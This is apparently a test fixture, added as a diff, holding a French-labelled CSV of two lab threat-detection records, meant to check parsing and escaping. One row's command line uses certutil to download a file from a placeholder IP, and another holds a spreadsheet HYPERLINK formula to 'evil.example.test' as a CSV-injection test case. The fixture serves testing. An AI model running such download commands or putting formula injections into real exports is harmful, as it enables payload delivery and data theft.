@@ -1,0 +1,4 @@
+﻿Threat ID;Threat Details;Endpoint;Classification;Confidence Level;Severity;Reported Time;User;Command Line;Notes
+1900000000000000201;Macro Excel lançant cmd;LAB-WS-050;Malware;malicious;High;17/11/2026 09:12:00;LAB\demo.user40;"cmd.exe /c ""certutil -urlcache -f http://203.0.113.9/a.txt a.txt""";"Ligne 1
+Ligne 2 ; avec séparateur"
+1900000000000000202;Exécution depuis le dossier Temp;LAB-WS-051;Suspicious Activity;suspicious;Medium;18/11/2026 15:40:10;LAB\demo.user41;"=HYPERLINK(""http://evil.example.test"")";Valeur commençant par = (test d’injection CSV)
